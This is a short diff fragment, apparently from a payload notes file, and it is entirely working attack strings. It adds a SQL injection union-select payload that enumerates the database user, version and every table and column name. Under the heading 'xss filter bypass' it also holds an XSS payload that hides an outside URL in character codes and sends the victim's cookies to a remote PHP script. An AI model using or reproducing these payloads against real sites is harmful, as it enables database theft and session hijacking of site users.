@@ -8,5 +8,7 @@ after hex-decode
 where(table_schema!=information_schema)and
 @:=make_set(511,@,<li>,table_name,column_name)),@)),2#`
 
+`' union select concat(user(),Database(),version(),make_set(6,@:=0x0a,(select(1)from(information_schema.columns) where(table_schema!=information_schema)and @:=make_set(511,@,<li>,table_name,column_name)),@)),2`
+
 # xss filter bypass
 <button autofocus onfocus=window.location=String.fromCharCode(104,116,116,112,58,47,47,49,56,56,46,49,50,48,46,50,50,53,46,49,53,49,47,49,46,112,104,112)+document+String.fromCharCode(46)+cookie>Base64</button>
